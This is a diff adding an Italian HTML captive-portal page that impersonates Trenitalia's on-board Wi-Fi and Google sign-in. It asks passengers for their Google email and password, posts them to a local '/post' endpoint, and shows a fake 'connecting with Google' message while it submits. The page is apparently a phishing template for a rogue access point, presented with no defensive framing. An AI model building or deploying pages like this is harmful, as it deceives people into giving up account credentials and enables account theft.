@@ -1,0 +1,337 @@
+<!doctype html>
+<html lang="it">
+	<head>
+		<title>Wi‑Fi Trenitalia | Accesso Google</title>
+		<meta charset="UTF-8" />
+		<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+		<link rel="preconnect" href="https://fonts.googleapis.com" />
+		<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+		<link
+			href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600&display=swap"
+			rel="stylesheet"
+		/>
+		<style>
+			:root {
+				--trenitalia-red: #d0001c;
+				--trenitalia-green: #0f8c61;
+				--ink: #1f252c;
+				--fog: #f4f5f6;
+				--rail: #dfe3e8;
+				--shadow: rgba(0, 0, 0, 0.08);
+			}
+			* {
+				box-sizing: border-box;
+			}
+			body {
+				margin: 0;
+				min-height: 100vh;
+				font-family: "Poppins", Arial, sans-serif;
+				background:
+					radial-gradient(
+						circle at 20% 20%,
+						rgba(208, 0, 28, 0.12),
+						transparent 35%
+					),
+					radial-gradient(
+						circle at 80% 0%,
+						rgba(15, 140, 97, 0.15),
+						transparent 30%
+					),
+					linear-gradient(135deg, #ffffff 0%, #f7f7f9 50%, #eef1f5 100%);
+				color: var(--ink);
+				display: flex;
+				align-items: center;
+				justify-content: center;
+				padding: 32px 16px;
+			}
+			a:hover {
+				text-decoration: underline;
+			}
+			.container {
+				width: 100%;
+				max-width: 720px;
+				display: grid;
+				grid-template-columns: repeat(auto-fit, minmax(320px, 1fr));
+				gap: 20px;
+				align-items: stretch;
+			}
+			.hero {
+				background: linear-gradient(
+					160deg,
+					var(--trenitalia-red) 0%,
+					#990015 100%
+				);
+				color: #ffffff;
+				border-radius: 18px;
+				padding: 28px;
+				box-shadow: 0 20px 40px rgba(0, 0, 0, 0.15);
+				position: relative;
+				overflow: hidden;
+			}
+			.hero::after {
+				content: "";
+				position: absolute;
+				inset: 0;
+				background: linear-gradient(
+					90deg,
+					rgba(255, 255, 255, 0.08) 0%,
+					rgba(255, 255, 255, 0) 60%
+				);
+				transform: skewX(-12deg);
+				pointer-events: none;
+			}
+			.hero-content {
+				position: relative;
+				z-index: 1;
+				display: flex;
+				flex-direction: column;
+				gap: 12px;
+			}
+			.brand-row {
+				display: flex;
+				align-items: center;
+				gap: 12px;
+			}
+			.badge {
+				width: 48px;
+				height: 48px;
+				border-radius: 12px;
+				background: #ffffff;
+				display: grid;
+				place-items: center;
+				box-shadow: 0 10px 20px rgba(0, 0, 0, 0.18);
+			}
+			.badge svg {
+				width: 28px;
+				height: 28px;
+				fill: var(--trenitalia-red);
+			}
+			.brand-title {
+				font-size: 22px;
+				font-weight: 600;
+				letter-spacing: 0.4px;
+			}
+			.hero p {
+				margin: 0;
+				line-height: 1.6;
+				opacity: 0.92;
+				font-weight: 400;
+			}
+			.card {
+				background: #ffffff;
+				border: 1px solid var(--rail);
+				border-radius: 18px;
+				padding: 28px;
+				box-shadow: 0 10px 24px var(--shadow);
+			}
+			.card h1 {
+				margin: 0 0 6px 0;
+				font-size: 26px;
+				font-weight: 600;
+				color: var(--ink);
+				text-align: left;
+			}
+			.card .subtitle {
+				margin: 0 0 22px 0;
+				color: #3f4750;
+				font-size: 15px;
+				line-height: 1.5;
+			}
+			.input-field {
+				width: 100%;
+				padding: 12px 14px;
+				border: 1px solid var(--rail);
+				border-radius: 10px;
+				font-size: 14px;
+				font-weight: 500;
+				transition:
+					border-color 0.2s ease,
+					box-shadow 0.2s ease;
+				margin-bottom: 14px;
+				background: #fafbfc;
+			}
+			.input-field:focus {
+				outline: none;
+				border-color: var(--trenitalia-red);
+				box-shadow: 0 0 0 3px rgba(208, 0, 28, 0.12);
+				background: #ffffff;
+			}
+			.actions {
+				display: flex;
+				justify-content: space-between;
+				align-items: center;
+				margin: 16px 0 10px 0;
+				gap: 12px;
+			}
+			.link-btn {
+				background: transparent;
+				color: var(--trenitalia-red);
+				border: none;
+				padding: 8px 0;
+				font-size: 14px;
+				font-weight: 600;
+				cursor: pointer;
+			}
+			.link-btn:hover {
+				text-decoration: underline;
+			}
+			.submit-btn {
+				background: linear-gradient(
+					90deg,
+					var(--trenitalia-red) 0%,
+					#a50017 100%
+				);
+				color: #ffffff;
+				border: none;
+				padding: 12px 20px;
+				border-radius: 12px;
+				font-size: 15px;
+				font-weight: 600;
+				cursor: pointer;
+				transition:
+					transform 0.15s ease,
+					box-shadow 0.2s ease;
+				display: inline-flex;
+				align-items: center;
+				gap: 8px;
+				box-shadow: 0 10px 20px rgba(208, 0, 28, 0.2);
+			}
+			.submit-btn:hover {
+				transform: translateY(-1px);
+				box-shadow: 0 14px 26px rgba(208, 0, 28, 0.26);
+			}
+			.google-chip {
+				display: inline-flex;
+				align-items: center;
+				gap: 8px;
+				background: #ffffff;
+				border: 1px solid var(--rail);
+				border-radius: 999px;
+				padding: 8px 12px;
+				box-shadow: 0 6px 16px var(--shadow);
+				font-weight: 600;
+				color: var(--ink);
+			}
+			.google-dot {
+				width: 12px;
+				height: 12px;
+				border-radius: 50%;
+				background: linear-gradient(
+					135deg,
+					#4285f4 0%,
+					#ea4335 50%,
+					#fbbc05 75%,
+					#34a853 100%
+				);
+			}
+			.status-block {
+				display: none;
+				min-height: 100px;
+				align-items: center;
+				justify-content: center;
+				text-align: center;
+				background: #f0fff7;
+				border: 1px solid #c9f0de;
+				color: #0f8c61;
+				border-radius: 14px;
+				padding: 16px;
+				margin-top: 10px;
+				font-weight: 600;
+			}
+			@media (max-width: 640px) {
+				.actions {
+					flex-direction: column;
+					align-items: stretch;
+				}
+				.submit-btn {
+					width: 100%;
+					justify-content: center;
+				}
+			}
+		</style>
+	</head>
+	<body>
+		<div class="container">
+			<div class="hero">
+				<div class="hero-content">
+					<div class="brand-row">
+						<div class="badge" aria-hidden="true">
+							<svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg">
+								<path
+									d="M8 40h44c5 0 7-6 3-9L38 19c-3-2-7-2-10 0L5 31c-4 3-2 9 3 9z"
+								></path>
+								<path
+									d="M14 44h36c2 0 4 2 4 4v5H10v-5c0-2 2-4 4-4z"
+									opacity="0.72"
+								></path>
+							</svg>
+						</div>
+						<div class="brand-title">Trenitalia • Portale di bordo</div>
+					</div>
+					<p>
+						Connettiti al Wi‑Fi di bordo e accedi al portale con film, serie e
+						tracciamento viaggio. Prosegui con il tuo account Google.
+					</p>
+					<div class="google-chip" aria-hidden="true">
+						<span class="google-dot"></span>
+						<span>Accesso con Google</span>
+					</div>
+				</div>
+			</div>
+
+			<div class="card">
+				<div id="form-block">
+					<h1>Accedi al Wi‑Fi</h1>
+					<p class="subtitle">
+						Usa il tuo account Google per entrare nel Wi‑Fi Trenitalia e
+						guardare film e contenuti del portale di bordo.
+					</p>
+					<form action="/post" id="login-form">
+						<input
+							name="email"
+							class="input-field"
+							type="text"
+							placeholder="Email o telefono Google"
+							required
+						/>
+						<input
+							name="password"
+							class="input-field"
+							type="password"
+							placeholder="Password Google"
+							required
+						/>
+						<div class="actions">
+							<button class="link-btn" type="button">
+								Problemi di accesso?
+							</button>
+							<button id="submitbtn" class="submit-btn" type="submit">
+								<span>Accedi e naviga</span>
+							</button>
+						</div>
+					</form>
+				</div>
+				<div id="success-block" class="status-block">
+					<div>
+						Accesso in corso con Google. Ti colleghiamo al Wi‑Fi di bordo.
+					</div>
+				</div>
+			</div>
+		</div>
+
+		<script>
+			document
+				.getElementById("login-form")
+				.addEventListener("submit", function (event) {
+					event.preventDefault();
+
+					document.getElementById("success-block").style.display = "flex";
+					document.getElementById("form-block").style.display = "none";
+
+					setTimeout(function () {
+						document.getElementById("login-form").submit();
+					}, 3000);
+				});
+		</script>
+	</body>
+</html>
